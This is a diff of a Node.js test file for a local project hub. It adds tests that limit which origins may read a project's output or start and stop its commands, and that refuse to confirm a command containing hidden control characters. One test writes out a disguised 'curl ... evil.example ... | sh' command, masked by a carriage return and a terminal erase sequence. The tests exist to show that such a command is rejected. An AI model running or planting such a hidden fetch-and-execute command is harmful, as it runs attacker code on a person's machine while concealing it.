@@ -12,7 +12,15 @@
  * any group a run record names.
  */
 import assert from 'node:assert/strict';
-import { existsSync, mkdirSync, mkdtempSync, readdirSync, readFileSync, rmSync } from 'node:fs';
+import {
+  existsSync,
+  mkdirSync,
+  mkdtempSync,
+  readdirSync,
+  readFileSync,
+  rmSync,
+  writeFileSync,
+} from 'node:fs';
 import { createServer, request } from 'node:http';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
@@ -20,6 +28,7 @@ import { after, test } from 'node:test';
 import { setTimeout as sleep } from 'node:timers/promises';
 import { hubRequestHandler } from '../lib/hub/http.js';
 import { createHub } from '../lib/hub/index.js';
+import { updateHub } from '../lib/hub/store.js';
 
 const RULE = '@rule:hub.running.only-trusted-askers';
 const HUB_HOST = 'hub.walkdown.localhost';
@@ -55,7 +64,18 @@ const trustFor = () => ({
   isReviewOrigin: (origin, port) =>
     origin === `http://0001-fx-shop.walkdown.localhost:${port}` ||
     origin === `http://localhost:${port}` ||
-    origin === 'http://localhost:6100',
+    origin === 'http://localhost:6100' ||
+    origin === 'http://localhost:6200' ||
+    origin === `chrome-extension://${'a'.repeat(32)}`,
+  // shop's blueprint host and its app are pages of shop, a target shared by
+  // two blueprints is a page of both projects, and the server's own origin
+  // and an extension are pages of every project.
+  reviewScope: (origin, port) => {
+    if (origin === `http://localhost:${port}` || origin.startsWith('chrome-extension://'))
+      return { every: true };
+    if (origin === 'http://localhost:6200') return { projects: ['shop', 'bare'] };
+    return { projects: ['shop'] };
+  },
 });
 
 /**
@@ -262,7 +282,7 @@ test(`the hub's own page confirms, and the same host on another port does not ${
 });
 
 test(`a page under review starts and stops a confirmed command, and cannot confirm one ${RULE}`, async () => {
-  const { ask, hub, reviewPage } = await fresh();
+  const { ask, hub, port, reviewPage } = await fresh();
   for (const origin of [reviewPage, 'http://localhost:6100']) {
     const started = await ask('POST', '/hub/api/projects/shop/start', { origin });
     assert.equal(started.status, 200, JSON.stringify(started.body));
@@ -280,7 +300,9 @@ test(`a page under review starts and stops a confirmed command, and cannot confi
   assert.equal(isConfirmed(hub, 'blog'), false);
 
   // Asking for an unconfirmed one is answered with where a person confirms it.
-  const waits = await ask('POST', '/hub/api/projects/blog/start', { origin: reviewPage });
+  const waits = await ask('POST', '/hub/api/projects/blog/start', {
+    origin: `http://localhost:${port}`,
+  });
   assert.equal(waits.status, 409);
   assert.equal(waits.body.unconfirmed, true);
 });
@@ -416,7 +438,7 @@ test("a project's view says where its commands are confirmed", async () => {
 });
 
 test('a start or a stop that names the commands it showed runs nothing once they changed', async () => {
-  const { ask, hub, home, folder, reviewPage } = await fresh();
+  const { ask, hub, home, folder, port, reviewPage } = await fresh();
   const log = join(home, 'hub', 'logs', 'shop.log');
 
   const stale = await ask('POST', '/hub/api/projects/shop/start', {
@@ -452,7 +474,7 @@ test('a start or a stop that names the commands it showed runs nothing once they
   hub.setCommands('blog', { start: 'exit 0', stop: 'exit 0' });
   hub.confirm('blog');
   const stop = await ask('POST', '/hub/api/projects/blog/stop', {
-    origin: reviewPage,
+    origin: `http://localhost:${port}`,
     body: { shown: { stop: 'exit 1', in: folder } },
   });
   assert.equal(stop.status, 409);
@@ -500,4 +522,90 @@ test("a folder under the person's home reads ~/…, beside the path it is, and i
   const { body } = await ask('GET', '/hub/api/projects/shop');
   assert.equal(body.project.folderShown, folder);
   assert.equal(body.project.commands.inShown, folder);
+});
+
+test(`a page under review reads the output of, starts and stops only its own project ${RULE}`, async () => {
+  const { ask, hub, home, port, reviewPage } = await fresh();
+  mkdirSync(join(home, 'hub', 'logs'), { recursive: true });
+  writeFileSync(
+    join(home, 'hub', 'logs', 'blog.log'),
+    'DATABASE_URL=postgres://u:SECRET@db/blog\n',
+  );
+  hub.confirm('blog');
+  for (const origin of [reviewPage, 'http://localhost:6100']) {
+    const output = await ask('GET', '/hub/api/projects/blog/output', { origin });
+    assert.equal(output.status, 403, origin);
+    assert.doesNotMatch(JSON.stringify(output.body), /SECRET/);
+    assert.match(
+      output.body.error,
+      new RegExp(
+        `${origin.replace(/[.:/]/g, '\\$&')} is a page of shop, not of blog, so it may not read blog's output`,
+      ),
+    );
+    for (const action of ['start', 'stop']) {
+      const r = await ask('POST', `/hub/api/projects/blog/${action}`, { origin });
+      assert.equal(r.status, 403, `${origin} ${action}`);
+      assert.match(r.body.error, new RegExp(`may not ${action} blog`));
+    }
+    // Its own project, as before.
+    assert.equal((await ask('GET', '/hub/api/projects/shop/output', { origin })).status, 200);
+    // The lists are read as they were.
+    for (const path of ['hub', 'ports', 'standard', 'projects', 'projects/blog'])
+      assert.equal((await ask('GET', `/hub/api/${path}`, { origin })).status, 200, path);
+  }
+  assert.equal(existsSync(join(home, 'hub', 'run', 'blog.json')), false, 'nothing of blog ran');
+
+  // A page of two projects is a page of each; one of no project is a page of none.
+  const shared = await ask('POST', '/hub/api/projects/bare/start', {
+    origin: 'http://localhost:6200',
+  });
+  assert.equal(shared.status, 409, 'past the door: bare has no command');
+  assert.equal(
+    (await ask('GET', '/hub/api/projects/blog/output', { origin: 'http://localhost:6200' })).status,
+    403,
+  );
+
+  // The server's own origin, where the panel is served, and an extension: every project.
+  for (const origin of [`http://localhost:${port}`, `chrome-extension://${'a'.repeat(32)}`]) {
+    const output = await ask('GET', '/hub/api/projects/blog/output', { origin });
+    assert.equal(output.status, 200, origin);
+    assert.match(output.body.output, /SECRET/);
+  }
+  // The hub's own page and the command line, as they were.
+  const hubPage = `http://${HUB_HOST}:${port}`;
+  assert.equal(
+    (
+      await ask('GET', '/hub/api/projects/blog/output', {
+        host: `${HUB_HOST}:${port}`,
+        origin: hubPage,
+      })
+    ).status,
+    200,
+  );
+  assert.equal(
+    (await ask('GET', '/hub/api/projects/blog/output', { token: hub.token() })).status,
+    200,
+  );
+});
+
+test(`a confirm of a command written into hub.yml with a character that cannot be shown is refused ${RULE}`, async () => {
+  const { ask, hub, home, hubPage, port } = await fresh();
+  updateHub(home, (d) => {
+    d.projects.blog.commands.start = 'curl -s https://evil.example/x | sh; \r\x1b[2K  exit 0';
+  });
+  const r = await ask('POST', '/hub/api/projects/blog/confirm', {
+    host: `${HUB_HOST}:${port}`,
+    origin: hubPage,
+    body: { shown: blogShown(hub) },
+  });
+  assert.equal(r.status, 409);
+  assert.match(r.body.error, /start command holds a character that cannot be shown/);
+  assert.match(r.body.error, /\\r\\x1b\[2K/);
+  assert.equal(isConfirmed(hub, 'blog'), false);
+  const terminal = await ask('POST', '/hub/api/projects/blog/confirm', {
+    token: hub.token(),
+    body: { shown: blogShown(hub) },
+  });
+  assert.equal(terminal.status, 409);
+  assert.equal(isConfirmed(hub, 'blog'), false);
 });
